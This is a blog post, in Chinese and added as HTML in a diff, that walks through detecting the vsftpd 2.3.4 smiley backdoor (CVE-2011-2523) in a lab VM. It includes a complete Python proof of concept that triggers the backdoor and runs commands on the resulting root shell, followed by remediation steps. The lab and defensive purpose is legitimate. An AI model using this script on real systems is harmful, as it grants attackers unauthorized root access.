@@ -1,0 +1,527 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8" />
+    <title>vsftpd 2.3.4 “笑脸后门”检测 | elden_lord的博客</title>
+    <meta name="author" content="Elden Lord" />
+    <meta name="description" content="" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>ELDEN_LORD的博客</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;ELDEN_LORD的博客</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+            <div class="article">
+    <div>
+        <h1>vsftpd 2.3.4 “笑脸后门”检测</h1>
+    </div>
+    <div class="info">
+        <span class="date">
+            <span class="icon">
+                <i class="fa-solid fa-calendar fa-fw"></i>
+            </span>
+            2026/11/20
+        </span>
+        
+        <span class="category">
+            <a href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">
+                <span class="icon">
+                    <i class="fa-solid fa-bookmark fa-fw"></i>
+                </span>
+                网络安全
+            </a>
+        </span>
+        
+        
+        <span class="tags">
+            <span class="icon">
+                <i class="fa-solid fa-tags fa-fw"></i>
+            </span>
+            
+            
+            <span class="tag">
+                
+                <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #ff7d73">
+                    渗透测试
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" style="color: #00bcd4">
+                    漏洞复现
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/vsftpd/" style="color: #ff7d73">
+                    vsftpd
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/CVE-2011-2523/" style="color: #03a9f4">
+                    CVE-2011-2523
+                </a>
+            </span>
+            
+        </span>
+        
+    </div>
+    
+    <div class="content" v-pre>
+        <blockquote>
+<p>环境：Kali + Metasploitable2 靶机（192.168.15.129），VMware NAT 模式。</p>
+</blockquote>
+<h2 id="一、这个漏洞是怎么回事"><a href="#一、这个漏洞是怎么回事" class="headerlink" title="一、这个漏洞是怎么回事"></a>一、这个漏洞是怎么回事</h2><p>2011 年，vsftpd 官方下载服务器被攻破，2.3.4 版本的源码包被换成了带后门的版本。后门的触发条件很简单：<strong>FTP 登录的用户名里带一个笑脸 <code>:)</code></strong>。只要用户名里出现这两个字符，vsftpd 就会以 root 权限在 <strong>6200 端口</strong>启动一个 <code>/bin/sh</code>。</p>
+<p>也就是说，攻击者不用知道任何账号密码，发一个带笑脸的用户名，就能拿到这台机器的 root shell。</p>
+<span id="more"></span>
+
+<h2 id="二、后门代码"><a href="#二、后门代码" class="headerlink" title="二、后门代码"></a>二、后门代码</h2><p>后门被插在 <code>str.c</code> 里，核心就是判断用户名里有 <code>:</code> 和 <code>)</code> 两个字符连着出现：</p>
+<pre><code class="language-c">/* str.c 中被插入的代码（简化示意） */
+if (p_str-&gt;p_buf[i] == 0x3a &amp;&amp; p_str-&gt;p_buf[i + 1] == 0x29) {
+    vsf_sysutil_extra();     /* 0x3a = &#39;:&#39;，0x29 = &#39;)&#39;，命中就去开后门 */
+}
+</code></pre>
+<p><code>vsf_sysutil_extra()</code> 里做的是：在 6200 端口监听 → 接受连接 → 把连接接到标准输入输出 → 执行 <code>/bin/sh</code>。因为 vsftpd 本身是 root 跑的，这个 shell 就是 root。</p>
+<h2 id="三、检测思路"><a href="#三、检测思路" class="headerlink" title="三、检测思路"></a>三、检测思路</h2><p>只比 banner 不保险（banner 可以改），所以分三步，三步都对上才判定：</p>
+<table>
+<thead>
+<tr>
+<th>步骤</th>
+<th>做什么</th>
+<th>判据</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>连 21 端口读 banner</td>
+<td>是不是 <code>vsftpd 2.3.4</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>发 <code>USER anonymous:)</code> + 任意密码</td>
+<td>触发后门</td>
+</tr>
+<tr>
+<td>3</td>
+<td>连 6200 端口执行 <code>id</code></td>
+<td>返回 <code>uid=0(root)</code> 才算确认</td>
+</tr>
+</tbody></table>
+<p>第 3 步是关键：6200 端口能连上不等于有后门，要看到 root 身份才算数。</p>
+<h2 id="四、PoC-源码（sm-py）"><a href="#四、PoC-源码（sm-py）" class="headerlink" title="四、PoC 源码（sm.py）"></a>四、PoC 源码（sm.py）</h2><pre><code class="language-python">#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+&quot;&quot;&quot;
+vsftpd 2.3.4 笑脸后门检测 PoC  (CVE-2011-2523)
+
+漏洞背景
+--------
+2011 年 vsftpd 官方源码包被替换，2.3.4 版本里被植入了一段与 FTP 功能
+无关的代码：只要 FTP 登录的用户名中出现笑脸 “:)”，后门就会以 root
+权限在本机 6200 端口启动一个 /bin/sh。
+
+检测思路（三步）
+---------------
+  1) 连接 21 端口，读 banner，看是否为 vsftpd 2.3.4；
+  2) 用带 “:)” 的用户名登录一次，触发后门；
+  3) 连接 6200 端口，执行 id，若返回 root 则证明后门存在。
+
+用法
+----
+  python3 sm.py -t 192.168.15.129
+  python3 sm.py -t 192.168.15.129 --delay 0.3
+  python3 sm.py -t 192.168.15.129 --check-only    # 只做版本识别
+
+退出码
+------
+  0  未发现后门
+  1  检测到后门
+  2  目标不可达 / 端口不可用
+&quot;&quot;&quot;
+
+import argparse
+import socket
+import sys
+import time
+
+SMILEY = &quot;:)&quot;
+BACKDOOR_PORT = 6200
+
+
+def recv_all(sock, timeout=2.0, max_bytes=4096):
+    &quot;&quot;&quot;尽量把 socket 里现有数据读完，超时即返回。&quot;&quot;&quot;
+    sock.settimeout(timeout)
+    data = b&quot;&quot;
+    try:
+        while len(data) &lt; max_bytes:
+            chunk = sock.recv(1024)
+            if not chunk:
+                break
+            data += chunk
+    except (socket.timeout, ConnectionResetError, OSError):
+        pass
+    return data
+
+
+def get_banner(host, port, timeout):
+    &quot;&quot;&quot;第 1 步：读 FTP 服务 banner。&quot;&quot;&quot;
+    with socket.create_connection((host, port), timeout=timeout) as s:
+        return recv_all(s, timeout).decode(&quot;utf-8&quot;, &quot;replace&quot;).strip()
+
+
+def trigger_backdoor(host, port, timeout):
+    &quot;&quot;&quot;第 2 步：用带笑脸的用户名登录，触发后门。&quot;&quot;&quot;
+    with socket.create_connection((host, port), timeout=timeout) as s:
+        recv_all(s, timeout)                       # 220 欢迎信息
+        s.sendall((&quot;USER anonymous%s\r\n&quot; % SMILEY).encode())
+        time.sleep(0.1)
+        recv_all(s, timeout)                       # 331 需要密码
+        s.sendall(b&quot;PASS anypass@123\r\n&quot;)
+        time.sleep(0.1)
+        recv_all(s, timeout)                       # 530 / 230 都无所谓
+
+
+def probe_backdoor(host, timeout, delay, tries=8):
+    &quot;&quot;&quot;第 3 步：连 6200 端口，执行 id 看权限。&quot;&quot;&quot;
+    for _ in range(tries):
+        try:
+            s = socket.create_connection((host, BACKDOOR_PORT), timeout=2)
+        except OSError:
+            time.sleep(delay)
+            continue
+        with s:
+            s.sendall(b&quot;id\n&quot;)
+            time.sleep(0.2)
+            out = recv_all(s, 1.5).decode(&quot;utf-8&quot;, &quot;replace&quot;).strip()
+        return out
+    return None
+
+
+def main():
+    parser = argparse.ArgumentParser(
+        description=&quot;vsftpd 2.3.4 笑脸后门（CVE-2011-2523）检测 PoC&quot;)
+    parser.add_argument(&quot;-t&quot;, &quot;--target&quot;, required=True, help=&quot;目标 IP，如 192.168.15.129&quot;)
+    parser.add_argument(&quot;-p&quot;, &quot;--port&quot;, type=int, default=21, help=&quot;FTP 端口，默认 21&quot;)
+    parser.add_argument(&quot;--timeout&quot;, type=float, default=5.0, help=&quot;连接超时（秒）&quot;)
+    parser.add_argument(&quot;--delay&quot;, type=float, default=0.5, help=&quot;6200 端口重试间隔（秒）&quot;)
+    parser.add_argument(&quot;--check-only&quot;, action=&quot;store_true&quot;, help=&quot;只识别版本，不触发后门&quot;)
+    args = parser.parse_args()
+
+    host = args.target
+    print(&quot;[*] 目标: %s:%d&quot; % (host, args.port))
+
+    # ---------- 第 1 步：版本识别 ----------
+    print(&quot;[1] 读取 FTP 服务 banner ...&quot;)
+    try:
+        banner = get_banner(host, args.port, args.timeout)
+    except OSError as e:
+        print(&quot;[-] 连接失败: %s&quot; % e)
+        return 2
+    print(&quot;    %s&quot; % banner)
+
+    version_hint = &quot;2.3.4&quot; in banner and &quot;vsftpd&quot; in banner.lower()
+    print(&quot;    [+] banner 命中 vsftpd 2.3.4，可能存在笑脸后门&quot;
+          if version_hint else &quot;    [!] banner 不是 vsftpd 2.3.4，继续做实际验证&quot;)
+
+    if args.check_only:
+        return 1 if version_hint else 0
+
+    # ---------- 第 2 步：触发后门 ----------
+    print(&quot;[2] 发送带笑脸的用户名触发后门 (USER anonymous:)) ...&quot;)
+    try:
+        trigger_backdoor(host, args.port, args.timeout)
+        print(&quot;    已发送 USER/PASS，等待后门在 %d 端口监听&quot; % BACKDOOR_PORT)
+    except OSError as e:
+        print(&quot;[-] 触发失败: %s&quot; % e)
+        return 2
+
+    # ---------- 第 3 步：验证后门 ----------
+    print(&quot;[3] 连接 %d 端口并执行 id ...&quot; % BACKDOOR_PORT)
+    time.sleep(args.delay)
+    output = probe_backdoor(host, args.timeout, args.delay)
+
+    if output is None:
+        print(&quot;    [-] %d 端口未响应，未发现后门&quot; % BACKDOOR_PORT)
+        return 0
+    print(&quot;    &quot; + output.replace(&quot;\n&quot;, &quot;\n    &quot;))
+
+    if &quot;uid=0&quot; in output:
+        print(&quot;[+] 存在 vsftpd 2.3.4 笑脸后门（CVE-2011-2523），已获得 root shell&quot;)
+        return 1
+    print(&quot;[?] %d 端口有响应，但未确认是 root shell，请人工核对&quot; % BACKDOOR_PORT)
+    return 0
+
+
+if __name__ == &quot;__main__&quot;:
+    try:
+        sys.stdout.reconfigure(encoding=&quot;utf-8&quot;, errors=&quot;replace&quot;)
+    except AttributeError:
+        pass
+    sys.exit(main())
+</code></pre>
+<p>只用了标准库，不用装第三方包。源码截图分三段：</p>
+<p><img src="/images/smiley/sm-code-1.png" alt="sm.py 源码 1-50 行"></p>
+<p><img src="/images/smiley/sm-code-2.png" alt="sm.py 源码 51-100 行"></p>
+<p><img src="/images/smiley/sm-code-3.png" alt="sm.py 源码 101-150 行"></p>
+<h2 id="五、测试过程"><a href="#五、测试过程" class="headerlink" title="五、测试过程"></a>五、测试过程</h2><h3 id="1-先确认版本"><a href="#1-先确认版本" class="headerlink" title="1. 先确认版本"></a>1. 先确认版本</h3><pre><code class="language-bash">nmap -sV -p 21 192.168.15.129
+</code></pre>
+<p>结果里能看到 <code>21/tcp open ftp vsftpd 2.3.4</code>，版本对得上。</p>
+<p><img src="/images/smiley/sm-nmap.png" alt="nmap 确认靶机版本"></p>
+<h3 id="2-运行-PoC"><a href="#2-运行-PoC" class="headerlink" title="2. 运行 PoC"></a>2. 运行 PoC</h3><pre><code class="language-bash">python3 sm.py -t 192.168.15.129
+</code></pre>
+<p>输出：</p>
+<pre><code class="language-text">[*] 目标: 192.168.15.129:21
+[1] 读取 FTP 服务 banner ...
+    220 (vsFTPd 2.3.4)
+    [+] banner 命中 vsftpd 2.3.4，可能存在笑脸后门
+[2] 发送带笑脸的用户名触发后门 (USER anonymous:)) ...
+    已发送 USER/PASS，等待后门在 6200 端口监听
+[3] 连接 6200 端口并执行 id ...
+    uid=0(root) gid=0(root)
+[+] 存在 vsftpd 2.3.4 笑脸后门（CVE-2011-2523），已获得 root shell
+</code></pre>
+<p>三步都命中：版本是 2.3.4，带笑脸的用户名触发成功，6200 端口返回的是 root 身份，说明后门确实存在。</p>
+<p><img src="/images/smiley/sm-run.png" alt="sm.py 运行结果"></p>
+<h3 id="3-只识别版本（不触发后门）"><a href="#3-只识别版本（不触发后门）" class="headerlink" title="3. 只识别版本（不触发后门）"></a>3. 只识别版本（不触发后门）</h3><pre><code class="language-bash">python3 sm.py -t 192.168.15.129 --check-only
+</code></pre>
+<pre><code class="language-text">[*] 目标: 192.168.15.129:21
+[1] 读取 FTP 服务 banner ...
+    220 (vsFTPd 2.3.4)
+    [+] banner 命中 vsftpd 2.3.4，可能存在笑脸后门
+</code></pre>
+<p>批量看版本时用这个，不会触发 6200 后门。</p>
+<h3 id="4-反向测试：没有-FTP-时不能误报"><a href="#4-反向测试：没有-FTP-时不能误报" class="headerlink" title="4. 反向测试：没有 FTP 时不能误报"></a>4. 反向测试：没有 FTP 时不能误报</h3><pre><code class="language-bash">python3 sm.py -t 192.168.15.131 --timeout 3
+</code></pre>
+<pre><code class="language-text">[*] 目标: 192.168.15.131:21
+[1] 读取 FTP 服务 banner ...
+[-] 连接失败: timed out
+</code></pre>
+<p>21 端口不通就直接报连接失败（退出码 2），不会硬说存在漏洞。</p>
+<h2 id="六、怎么修、怎么防"><a href="#六、怎么修、怎么防" class="headerlink" title="六、怎么修、怎么防"></a>六、怎么修、怎么防</h2><ol>
+<li><strong>升级</strong>：vsftpd 升到 2.3.5 以上（或 3.x），别用带后门的 2.3.4；</li>
+<li><strong>核对来源</strong>：从官网下载，校验签名和哈希，别用来路不明的安装包；</li>
+<li><strong>封端口</strong>：防火墙禁止外部访问 6200，后门开了也连不上；</li>
+<li><strong>排查</strong>：生产环境如果还在用 2.3.4，检查 6200 端口和 vsftpd 进程，必要时重装。</li>
+</ol>
+<h2 id="七、小结"><a href="#七、小结" class="headerlink" title="七、小结"></a>七、小结</h2><p>这次算是第一次自己写“检测工具”，而不是直接跑别人现成的脚本。</p>
+<p>最大的体会是：光看 banner 说明不了什么，必须真的连上去、执行 <code>id</code>、看到 <code>uid=0(root)</code> 才算证据；同时也要测一下不存在的目标，确认不会乱报。这样写出来的脚本才算能用。</p>
+<h2 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h2><ul>
+<li><a target="_blank" rel="noopener" href="https://nvd.nist.gov/vuln/detail/CVE-2011-2523">CVE-2011-2523</a></li>
+<li><a target="_blank" rel="noopener" href="http://scarybeastsecurity.blogspot.com/2011/07/alert-vsftpd-download-backdoored.html">vsftpd 官方下载被植入后门（scarybeastsecurity）</a></li>
+<li><a target="_blank" rel="noopener" href="https://svn.nmap.org/nmap/scripts/ftp-vsftpd-backdoor.nse">Nmap NSE 脚本 ftp-vsftpd-backdoor</a></li>
+</ul>
+
+    </div>
+    
+    
+    
+    
+    <div id="comment">
+        <div id="giscus-container" class="giscus"></div>
+    </div>
+    
+    
+    
+    
+</div>
+
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2022 - 2026 elden_lord的博客
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;Elden Lord
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <script src="/js/main.js"></script>
+    
+    
+<script
+    src="https://giscus.app/client.js"
+    data-repo="aoligei11172/aoligei11172.github.io"
+    data-repo-id="R_kgDOR5V77g"
+    data-category="General"
+    data-category-id="DIC_kwDOR5V77s4DKNkA"
+    data-mapping="pathname"
+    data-strict="0"
+    data-reactions-enabled="1"
+    data-emit-metadata="0"
+    data-input-position="bottom"
+    data-theme="preferred_color_scheme"
+    data-lang="zh-CN"
+    crossorigin
+    async
+></script>
+
+
+
+
+
+    
+</body>
+</html>
